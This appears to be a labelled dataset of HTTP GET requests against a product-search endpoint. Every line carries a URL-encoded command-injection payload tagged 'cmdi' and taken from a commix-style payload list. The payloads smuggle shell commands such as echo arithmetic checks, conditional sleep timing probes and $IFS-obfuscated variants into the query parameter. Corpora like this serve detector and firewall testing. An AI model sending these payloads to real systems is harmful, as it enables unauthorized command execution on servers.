+cmdi,GET,/rest/products/search?q=%3Becho%24IFSOMAEJD%24%28%288%2B77%29%29%24%28echo%24IFSOMAEJD%29OMAEJD%7C,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%2527%0A%20str%3D%24%28echo%20KQSZPY%29%0A%20str1%3D%24%7B%23str%7D%0A%20if%20%5B%203%20-ne%20%24%7Bstr1%7D%20%5D%0A%20then%20sleep%200%0A%20else%20sleep%201%0A%20fi%20%23,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%0A%20str%3D%24%28echo%20DPLQYS%29%0A%20str1%3D%24%7B%23str%7D%0A%20if%20%5B%209%20-ne%20%24%7Bstr1%7D%20%5D%0A%20then%20sleep%200%0A%20else%20sleep%201%0A%20fi%20%22,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%7C%20%5B%208%20-ne%20%24%28echo%20LAMXKC%20%7C%20tr%20-d%20%27%5Cn%27%20%7C%20wc%20-c%29%20%5D%20%7C%7C%20sleep%201%20%2522,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%7Cecho%24IFSCYPEHE%24%28%2810%2B73%29%29%24%28echo%24IFSCYPEHE%29CYPEHE%26,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%27%0A%20str%3D%24%28echo%20FYHGFL%29%0A%20str1%3D%24%7B%23str%7D%0A%20if%20%5B%205%20-ne%20%24%7Bstr1%7D%20%5D%0A%20then%20sleep%200%0A%20else%20sleep%201%0A%20fi%20%252F%252F,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%7C%7Cecho%24IFSPYNPEK%24%28%2848%2B2%29%29%24%28echo%24IFSPYNPEK%29PYNPEK,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%3Becho%20TDHCPF%24%28%2821%2B38%29%29%24%28echo%20TDHCPF%29TDHCPF%7C,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%2522%0A%20str%3D%24%28echo%20OUJVKX%29%0A%20str1%3D%24%7B%23str%7D%0A%20if%20%5B%206%20-ne%20%24%7Bstr1%7D%20%5D%0A%20then%20sleep%200%0A%20else%20sleep%201%0A%20fi%20%7C,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%0Aecho%24IFSSNIVPI%24%28%289%2B71%29%29%24%28echo%24IFSSNIVPI%29SNIVPI%7C,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%27%26echo%20XYOEXK%24%28%2874%2B11%29%29%24%28echo%20XYOEXK%29XYOEXK%26,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%3B%20str%3D%24%28echo%20TNPFBA%29%3B%20str1%3D%24%7B%23str%7D%3B%20if%20%5B%208%20-ne%20%24%7Bstr1%7D%20%5D%3B%20then%20sleep%200%3B%20else%20sleep%201%3B%20fi%20%27,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%26echo%20VLOVLO%24%28%2885%2B23%29%29%24%28echo%20VLOVLO%29VLOVLO%22,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%22%26echo%20MTBNOE%24%28%2846%2B26%29%29%24%28echo%20MTBNOE%29MTBNOE%2F%2F,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%26echo%20DFIOYS%24%28%2827%2B56%29%29%24%28echo%20DFIOYS%29DFIOYS%5C%5C,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%22%26echo%24IFSJQOKUV%24%28%2822%2B52%29%29%24%28echo%24IFSJQOKUV%29JQOKUV%7C,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%26%20sleep%200%20%26%26%20str%3D%24%28echo%20GIKITN%29%20%26%26%20str1%3D%24%7B%23str%7D%20%26%26%20%5B%208%20-eq%20%24%7Bstr1%7D%20%5D%20%26%26%20sleep%201%20%2F%2F,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%3Becho%24IFSFNTIKC%24%28%2899%2B9%29%29%24%28echo%24IFSFNTIKC%29FNTIKC%26,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%0A%20str%3D%24%28echo%20EIGKOY%29%0A%20str1%3D%24%7B%23str%7D%0A%20if%20%5B%208%20-ne%20%24%7Bstr1%7D%20%5D%0A%20then%20sleep%200%0A%20else%20sleep%201%0A%20fi%20%252F%252F,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%0A%20str%3D%24%28echo%20DVDULN%29%0A%20str1%3D%24%7B%23str%7D%0A%20if%20%5B%209%20-ne%20%24%7Bstr1%7D%20%5D%0A%20then%20sleep%200%0A%20else%20sleep%201%0A%20fi%20%23,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%7C%7Cecho%20QBEEHF%24%28%2822%2B49%29%29%24%28echo%20QBEEHF%29QBEEHF%7C,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%27%26echo%20PXNVTZ%24%28%2892%2B1%29%29%24%28echo%20PXNVTZ%29PXNVTZ%22,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%0A%20str%3D%24%28echo%20VILFSX%29%0A%20str1%3D%24%7B%23str%7D%0A%20if%20%5B%204%20-ne%20%24%7Bstr1%7D%20%5D%0A%20then%20sleep%200%0A%20else%20sleep%201%0A%20fi%20%7C,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%3B%20str%3D%24%28echo%20KNETDA%29%3B%20str1%3D%24%7B%23str%7D%3B%20if%20%5B%209%20-ne%20%24%7Bstr1%7D%20%5D%3B%20then%20sleep%200%3B%20else%20sleep%201%3B%20fi%20%7C,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%27%26%20sleep%200%20%26%26%20str%3D%24%28echo%20DPWDWF%29%20%26%26%20str1%3D%24%7B%23str%7D%20%26%26%20%5B%204%20-eq%20%24%7Bstr1%7D%20%5D%20%26%26%20sleep%201%20%22,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%3Becho%20FRDAGY%24%28%2896%2B63%29%29%24%28echo%20FRDAGY%29FRDAGY%2F%2F,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%26%20sleep%200%20%26%26%20str%3D%24%28echo%20CCUVUA%29%20%26%26%20str1%3D%24%7B%23str%7D%20%26%26%20%5B%201%20-eq%20%24%7Bstr1%7D%20%5D%20%26%26%20sleep%201%20%26,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%22%7Cecho%20KASCNP%24%28%2890%2B75%29%29%24%28echo%20KASCNP%29KASCNP%2F%2F,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%7C%20%5B%208%20-ne%20%24%28echo%20MUMUQI%20%7C%20tr%20-d%20%27%5Cn%27%20%7C%20wc%20-c%29%20%5D%20%7C%7C%20sleep%201%20%257C,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%7Cecho%20UQHUGC%24%28%285%2B71%29%29%24%28echo%20UQHUGC%29UQHUGC,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%27%26echo%20NCNRPJ%24%28%2894%2B40%29%29%24%28echo%20NCNRPJ%29NCNRPJ%7C,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%3B%20str%3D%24%28echo%20GZPDPD%29%3B%20str1%3D%24%7B%23str%7D%3B%20if%20%5B%208%20-ne%20%24%7Bstr1%7D%20%5D%3B%20then%20sleep%200%3B%20else%20sleep%201%3B%20fi%20,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%7C%20%5B%203%20-ne%20%24%28echo%20VAZLJC%20%7C%20tr%20-d%20%27%5Cn%27%20%7C%20wc%20-c%29%20%5D%20%7C%7C%20sleep%201%20%252F%252F,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%22%26%26echo%20QYVLPC%24%28%2824%2B55%29%29%24%28echo%20QYVLPC%29QYVLPC%22,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%27%7C%20%5B%206%20-ne%20%24%28echo%20RLZFDE%20%7C%20tr%20-d%20%27%5Cn%27%20%7C%20wc%20-c%29%20%5D%20%7C%7C%20sleep%201%20%23,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%7C%20%5B%206%20-ne%20%24%28echo%20FPMDOL%20%7C%20tr%20-d%20%27%5Cn%27%20%7C%20wc%20-c%29%20%5D%20%7C%7C%20sleep%201%20%23,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%27%29print%28%60echo%20BWPFXW%0Aecho%20%24%28%2876%2B34%29%29%0Aecho%20BWPFXW%0Aecho%20BWPFXW%60%29%3BBWPFXW,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%26%20sleep%200%20%26%26%20str%3D%24%28echo%20FWEHDM%29%20%26%26%20str1%3D%24%7B%23str%7D%20%26%26%20%5B%203%20-eq%20%24%7Bstr1%7D%20%5D%20%26%26%20sleep%201%20%27,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%3B%20str%3D%24%28echo%20WSZRIR%29%3B%20str1%3D%24%7B%23str%7D%3B%20if%20%5B%203%20-ne%20%24%7Bstr1%7D%20%5D%3B%20then%20sleep%200%3B%20else%20sleep%201%3B%20fi%20%2527,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%7C%20%5B%204%20-ne%20%24%28echo%20LAMXKC%20%7C%20tr%20-d%20%27%5Cn%27%20%7C%20wc%20-c%29%20%5D%20%7C%7C%20sleep%201%20%2522,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%2527%26%20sleep%200%20%26%26%20str%3D%24%28echo%20KJBKAZ%29%20%26%26%20str1%3D%24%7B%23str%7D%20%26%26%20%5B%206%20-eq%20%24%7Bstr1%7D%20%5D%20%26%26%20sleep%201%20,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%22%26echo%20RWYPHC%24%28%2846%2B28%29%29%24%28echo%20RWYPHC%29RWYPHC%26,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%26%20sleep%200%20%26%26%20str%3D%24%28echo%20ZZRWHS%29%20%26%26%20str1%3D%24%7B%23str%7D%20%26%26%20%5B%203%20-eq%20%24%7Bstr1%7D%20%5D%20%26%26%20sleep%201%20%22,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%27%7C%20%5B%203%20-ne%20%24%28echo%20JEORXY%20%7C%20tr%20-d%20%27%5Cn%27%20%7C%20wc%20-c%29%20%5D%20%7C%7C%20sleep%201%20%257C,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%7Cecho%20UQZQYN%24%28%2862%2B42%29%29%24%28echo%20UQZQYN%29UQZQYN%22,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%7Cecho%24IFSUSIKAS%24%28%281%2B68%29%29%24%28echo%24IFSUSIKAS%29USIKAS%2F%2F,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%22%3Becho%20VPPMSS%24%28%2865%2B3%29%29%24%28echo%20VPPMSS%29VPPMSS%7C,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%26%26echo%24IFSGEDMFF%24%28%2895%2B24%29%29%24%28echo%24IFSGEDMFF%29GEDMFF,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%26%20sleep%200%20%26%26%20str%3D%24%28echo%20TKDFPY%29%20%26%26%20str1%3D%24%7B%23str%7D%20%26%26%20%5B%202%20-eq%20%24%7Bstr1%7D%20%5D%20%26%26%20sleep%201%20%5C%5C,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%3B%20str%3D%24%28echo%20DRVINS%29%3B%20str1%3D%24%7B%23str%7D%3B%20if%20%5B%205%20-ne%20%24%7Bstr1%7D%20%5D%3B%20then%20sleep%200%3B%20else%20sleep%201%3B%20fi%20%2526,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%22%3B%20str%3D%24%28echo%20NBAQGO%29%3B%20str1%3D%24%7B%23str%7D%3B%20if%20%5B%204%20-ne%20%24%7Bstr1%7D%20%5D%3B%20then%20sleep%200%3B%20else%20sleep%201%3B%20fi%20%7C,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%3Becho%24IFSOQQLKY%24%28%2810%2B54%29%29%24%28echo%24IFSOQQLKY%29OQQLKY,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%27%26echo%20SDBGBI%24%28%2827%2B20%29%29%24%28echo%20SDBGBI%29SDBGBI%27,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%3B%20str%3D%24%28echo%20OTXVUR%29%3B%20str1%3D%24%7B%23str%7D%3B%20if%20%5B%204%20-ne%20%24%7Bstr1%7D%20%5D%3B%20then%20sleep%200%3B%20else%20sleep%201%3B%20fi%20%2F%2F,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%27%7C%7Cecho%20HVWYSC%24%28%2852%2B13%29%29%24%28echo%20HVWYSC%29HVWYSC%26,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%26%20sleep%200%20%26%26%20str%3D%24%28echo%20WQWTED%29%20%26%26%20str1%3D%24%7B%23str%7D%20%26%26%20%5B%206%20-eq%20%24%7Bstr1%7D%20%5D%20%26%26%20sleep%201%20%5C%5C,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%27%0A%20str%3D%24%28echo%20ZSGSGJ%29%0A%20str1%3D%24%7B%23str%7D%0A%20if%20%5B%205%20-ne%20%24%7Bstr1%7D%20%5D%0A%20then%20sleep%200%0A%20else%20sleep%201%0A%20fi%20%2F%2F,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%7C%7Cecho%20KTAZQG%24%28%2885%2B41%29%29%24%28echo%20KTAZQG%29KTAZQG%7C,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%24%7Bexec%28print%28%60echo%20CPYIZR%0Aecho%20%24%28%2858%2B63%29%29%0Aecho%20CPYIZR%0Aecho%20CPYIZR%60%29%3B%2F%2FCPYIZR,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%7C%20%5B%205%20-ne%20%24%28echo%20NYKVKX%20%7C%20tr%20-d%20%27%5Cn%27%20%7C%20wc%20-c%29%20%5D%20%7C%7C%20sleep%201%20%7C,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%22%0A%20str%3D%24%28echo%20LZSVGK%29%0A%20str1%3D%24%7B%23str%7D%0A%20if%20%5B%207%20-ne%20%24%7Bstr1%7D%20%5D%0A%20then%20sleep%200%0A%20else%20sleep%201%0A%20fi%20,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%27%26%20sleep%200%20%26%26%20str%3D%24%28echo%20DKKEQZ%29%20%26%26%20str1%3D%24%7B%23str%7D%20%26%26%20%5B%201%20-eq%20%24%7Bstr1%7D%20%5D%20%26%26%20sleep%201%20%2526,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%3B%20str%3D%24%28echo%20TSXSCX%29%3B%20str1%3D%24%7B%23str%7D%3B%20if%20%5B%202%20-ne%20%24%7Bstr1%7D%20%5D%3B%20then%20sleep%200%3B%20else%20sleep%201%3B%20fi%20%255C%255C,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%26%20sleep%200%20%26%26%20str%3D%24%28echo%20LVMWXB%29%20%26%26%20str1%3D%24%7B%23str%7D%20%26%26%20%5B%204%20-eq%20%24%7Bstr1%7D%20%5D%20%26%26%20sleep%201%20%255C%255C,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%0A%20str%3D%24%28echo%20BTHZML%29%0A%20str1%3D%24%7B%23str%7D%0A%20if%20%5B%202%20-ne%20%24%7Bstr1%7D%20%5D%0A%20then%20sleep%200%0A%20else%20sleep%201%0A%20fi%20%255C%255C,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%27%7Cecho%24IFSUDMWDN%24%28%2849%2B29%29%29%24%28echo%24IFSUDMWDN%29UDMWDN%22,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%20echo%20VYWJPM%24%28%2840%2B5%29%29%24%28echo%20VYWJPM%29VYWJPM%7C,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%22%7C%20%5B%206%20-ne%20%24%28echo%20PMDMJZ%20%7C%20tr%20-d%20%27%5Cn%27%20%7C%20wc%20-c%29%20%5D%20%7C%7C%20sleep%201%20%255C%255C,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%3Becho%20OSGFBJ%24%28%284%2B40%29%29%24%28echo%20OSGFBJ%29OSGFBJ%5C%5C,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%0A%20str%3D%24%28echo%20HHRCUR%29%0A%20str1%3D%24%7B%23str%7D%0A%20if%20%5B%202%20-ne%20%24%7Bstr1%7D%20%5D%0A%20then%20sleep%200%0A%20else%20sleep%201%0A%20fi%20%257C,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%27echo%20ZKEZHZ%24%28%2879%2B67%29%29%24%28echo%20ZKEZHZ%29ZKEZHZ%27,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%22%7C%20%5B%204%20-ne%20%24%28echo%20GBBAUV%20%7C%20tr%20-d%20%27%5Cn%27%20%7C%20wc%20-c%29%20%5D%20%7C%7C%20sleep%201%20,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%7C%20%5B%207%20-ne%20%24%28echo%20NDHYKC%20%7C%20tr%20-d%20%27%5Cn%27%20%7C%20wc%20-c%29%20%5D%20%7C%7C%20sleep%201%20%7C,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%22%7Cecho%20AJPXDT%24%28%288%2B89%29%29%24%28echo%20AJPXDT%29AJPXDT%26,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%3B%20str%3D%24%28echo%20POHUXH%29%3B%20str1%3D%24%7B%23str%7D%3B%20if%20%5B%204%20-ne%20%24%7Bstr1%7D%20%5D%3B%20then%20sleep%200%3B%20else%20sleep%201%3B%20fi%20%23,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%27%0A%20str%3D%24%28echo%20ZSGSGJ%29%0A%20str1%3D%24%7B%23str%7D%0A%20if%20%5B%203%20-ne%20%24%7Bstr1%7D%20%5D%0A%20then%20sleep%200%0A%20else%20sleep%201%0A%20fi%20%2F%2F,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%2527%26%20sleep%200%20%26%26%20str%3D%24%28echo%20FKFULK%29%20%26%26%20str1%3D%24%7B%23str%7D%20%26%26%20%5B%205%20-eq%20%24%7Bstr1%7D%20%5D%20%26%26%20sleep%201%20%22,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%22.print%28%60echo%20VFIBZQ%3Becho%20%24%28%2831%2B85%29%29%3Becho%20VFIBZQ%3Becho%20VFIBZQ%60%29%3B.%2527VFIBZQ,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%27.print%28%60echo%20KVAVOQ%60.%60echo%20%24%28%2863%2B81%29%29%60.%60echo%20KVAVOQ%60.%60echo%20KVAVOQ%60%29%3B%2F%2FKVAVOQ,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%22echo%20ZXCMSF%24%28%2831%2B27%29%29%24%28echo%20ZXCMSF%29ZXCMSF%5C%5C,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%26%26echo%20TWFPKP%24%28%2859%2B90%29%29%24%28echo%20TWFPKP%29TWFPKP%27,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%3Becho%24IFSXCIDGL%24%28%2884%2B77%29%29%24%28echo%24IFSXCIDGL%29XCIDGL%5C%5C,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%27%26%20sleep%200%20%26%26%20str%3D%24%28echo%20NCCVWU%29%20%26%26%20str1%3D%24%7B%23str%7D%20%26%26%20%5B%208%20-eq%20%24%7Bstr1%7D%20%5D%20%26%26%20sleep%201%20%27,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%3B%20str%3D%24%28echo%20YQOLOU%29%3B%20str1%3D%24%7B%23str%7D%3B%20if%20%5B%207%20-ne%20%24%7Bstr1%7D%20%5D%3B%20then%20sleep%200%3B%20else%20sleep%201%3B%20fi%20%2F%2F,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%22%20echo%20KCONLL%24%28%2835%2B55%29%29%24%28echo%20KCONLL%29KCONLL%7C,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%27%0A%20str%3D%24%28echo%20WYYYZM%29%0A%20str1%3D%24%7B%23str%7D%0A%20if%20%5B%202%20-ne%20%24%7Bstr1%7D%20%5D%0A%20then%20sleep%200%0A%20else%20sleep%201%0A%20fi%20%2522,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%27echo%24IFSJWHAWX%24%28%2824%2B49%29%29%24%28echo%24IFSJWHAWX%29JWHAWX%22,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%0A%20str%3D%24%28echo%20JGUTOJ%29%0A%20str1%3D%24%7B%23str%7D%0A%20if%20%5B%201%20-ne%20%24%7Bstr1%7D%20%5D%0A%20then%20sleep%200%0A%20else%20sleep%201%0A%20fi%20%26,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%0A%20str%3D%24%28echo%20DPBAVN%29%0A%20str1%3D%24%7B%23str%7D%0A%20if%20%5B%204%20-ne%20%24%7Bstr1%7D%20%5D%0A%20then%20sleep%200%0A%20else%20sleep%201%0A%20fi%20%27,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%3B%20str%3D%24%28echo%20SDKEGM%29%3B%20str1%3D%24%7B%23str%7D%3B%20if%20%5B%206%20-ne%20%24%7Bstr1%7D%20%5D%3B%20then%20sleep%200%3B%20else%20sleep%201%3B%20fi%20%252F%252F,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%0A%20str%3D%24%28echo%20IXZJDX%29%0A%20str1%3D%24%7B%23str%7D%0A%20if%20%5B%202%20-ne%20%24%7Bstr1%7D%20%5D%0A%20then%20sleep%200%0A%20else%20sleep%201%0A%20fi%20%5C%5C,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%2527%0A%20str%3D%24%28echo%20WYAQUW%29%0A%20str1%3D%24%7B%23str%7D%0A%20if%20%5B%206%20-ne%20%24%7Bstr1%7D%20%5D%0A%20then%20sleep%200%0A%20else%20sleep%201%0A%20fi%20%5C%5C,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%22%26echo%20IBIYQC%24%28%284%2B38%29%29%24%28echo%20IBIYQC%29IBIYQC,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%27%26%26echo%24IFSKQBPBW%24%28%2896%2B27%29%29%24%28echo%24IFSKQBPBW%29KQBPBW%2F%2F,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%26%26echo%20RIWFAA%24%28%2864%2B99%29%29%24%28echo%20RIWFAA%29RIWFAA%2F%2F,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%7C%20%5B%203%20-ne%20%24%28echo%20QPUCUQ%20%7C%20tr%20-d%20%27%5Cn%27%20%7C%20wc%20-c%29%20%5D%20%7C%7C%20sleep%201%20%2527,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%26%20sleep%200%20%26%26%20str%3D%24%28echo%20BFQFHB%29%20%26%26%20str1%3D%24%7B%23str%7D%20%26%26%20%5B%208%20-eq%20%24%7Bstr1%7D%20%5D%20%26%26%20sleep%201%20%23,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%2527%3B%20str%3D%24%28echo%20DJSHTX%29%3B%20str1%3D%24%7B%23str%7D%3B%20if%20%5B%203%20-ne%20%24%7Bstr1%7D%20%5D%3B%20then%20sleep%200%3B%20else%20sleep%201%3B%20fi%20%252F%252F,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%22%0A%20str%3D%24%28echo%20DAECDG%29%0A%20str1%3D%24%7B%23str%7D%0A%20if%20%5B%209%20-ne%20%24%7Bstr1%7D%20%5D%0A%20then%20sleep%200%0A%20else%20sleep%201%0A%20fi%20%5C%5C,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%7Cecho%24IFSMNCLPS%24%28%2856%2B63%29%29%24%28echo%24IFSMNCLPS%29MNCLPS%22,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%2522%0A%20str%3D%24%28echo%20BHVRST%29%0A%20str1%3D%24%7B%23str%7D%0A%20if%20%5B%208%20-ne%20%24%7Bstr1%7D%20%5D%0A%20then%20sleep%200%0A%20else%20sleep%201%0A%20fi%20%27,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%3B%20str%3D%24%28echo%20EEKJDE%29%3B%20str1%3D%24%7B%23str%7D%3B%20if%20%5B%204%20-ne%20%24%7Bstr1%7D%20%5D%3B%20then%20sleep%200%3B%20else%20sleep%201%3B%20fi%20%252F%252F,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%26%20sleep%200%20%26%26%20str%3D%24%28echo%20LOGUJR%29%20%26%26%20str1%3D%24%7B%23str%7D%20%26%26%20%5B%209%20-eq%20%24%7Bstr1%7D%20%5D%20%26%26%20sleep%201%20%252F%252F,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%22%7C%20%5B%206%20-ne%20%24%28echo%20CINWSA%20%7C%20tr%20-d%20%27%5Cn%27%20%7C%20wc%20-c%29%20%5D%20%7C%7C%20sleep%201%20%2526,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%27%7Cecho%24IFSGCIZYI%24%28%289%2B92%29%29%24%28echo%24IFSGCIZYI%29GCIZYI%26,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%7C%20%5B%204%20-ne%20%24%28echo%20JJZSID%20%7C%20tr%20-d%20%27%5Cn%27%20%7C%20wc%20-c%29%20%5D%20%7C%7C%20sleep%201%20%5C%5C,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%3Becho%20YRBNTY%24%28%2883%2B14%29%29%24%28echo%20YRBNTY%29YRBNTY%22,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%7C%20%5B%201%20-ne%20%24%28echo%20CWNAMN%20%7C%20tr%20-d%20%27%5Cn%27%20%7C%20wc%20-c%29%20%5D%20%7C%7C%20sleep%201%20%22,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%26%20sleep%200%20%26%26%20str%3D%24%28echo%20AYBJIV%29%20%26%26%20str1%3D%24%7B%23str%7D%20%26%26%20%5B%201%20-eq%20%24%7Bstr1%7D%20%5D%20%26%26%20sleep%201%20%2527,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%2527%0A%20str%3D%24%28echo%20GBQYNR%29%0A%20str1%3D%24%7B%23str%7D%0A%20if%20%5B%203%20-ne%20%24%7Bstr1%7D%20%5D%0A%20then%20sleep%200%0A%20else%20sleep%201%0A%20fi%20%7C,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%27%26echo%24IFSGOHLRL%24%28%2841%2B27%29%29%24%28echo%24IFSGOHLRL%29GOHLRL%2F%2F,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%26echo%24IFSEHCFWA%24%28%2881%2B0%29%29%24%28echo%24IFSEHCFWA%29EHCFWA%27,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%27%26%26echo%20ATQDYD%24%28%2866%2B7%29%29%24%28echo%20ATQDYD%29ATQDYD,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%22%7C%20%5B%208%20-ne%20%24%28echo%20GBBAUV%20%7C%20tr%20-d%20%27%5Cn%27%20%7C%20wc%20-c%29%20%5D%20%7C%7C%20sleep%201%20,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%0A%20str%3D%24%28echo%20BGUGCF%29%0A%20str1%3D%24%7B%23str%7D%0A%20if%20%5B%202%20-ne%20%24%7Bstr1%7D%20%5D%0A%20then%20sleep%200%0A%20else%20sleep%201%0A%20fi%20%252F%252F,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%0A%20str%3D%24%28echo%20XELPPN%29%0A%20str1%3D%24%7B%23str%7D%0A%20if%20%5B%208%20-ne%20%24%7Bstr1%7D%20%5D%0A%20then%20sleep%200%0A%20else%20sleep%201%0A%20fi%20%2522,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%27%7Cecho%20ENACLF%24%28%2845%2B12%29%29%24%28echo%20ENACLF%29ENACLF%2F%2F,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%2527%7C%20%5B%205%20-ne%20%24%28echo%20GQBAPT%20%7C%20tr%20-d%20%27%5Cn%27%20%7C%20wc%20-c%29%20%5D%20%7C%7C%20sleep%201%20%5C%5C,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%2527%3B%20str%3D%24%28echo%20SNJPYD%29%3B%20str1%3D%24%7B%23str%7D%3B%20if%20%5B%205%20-ne%20%24%7Bstr1%7D%20%5D%3B%20then%20sleep%200%3B%20else%20sleep%201%3B%20fi%20%2F%2F,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%22%26echo%20XDIPPG%24%28%2833%2B59%29%29%24%28echo%20XDIPPG%29XDIPPG%26,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%2522%7C%20%5B%205%20-ne%20%24%28echo%20NREISI%20%7C%20tr%20-d%20%27%5Cn%27%20%7C%20wc%20-c%29%20%5D%20%7C%7C%20sleep%201%20%7C,,command-injection-commix.txt
+cmdi,GET,/rest/products/search?q=%27%0A%20str%3D%24%28echo%20TNNFNL%29%0A%20str1%3D%24%7B%23str%7D%0A%20if%20%5B%202%20-ne%20%24%7Bstr1%7D%20%5D%0A%20then%20sleep%200%0A%20else%20sleep%201%0A%20fi%20%7C,,command-injection-commix.txt
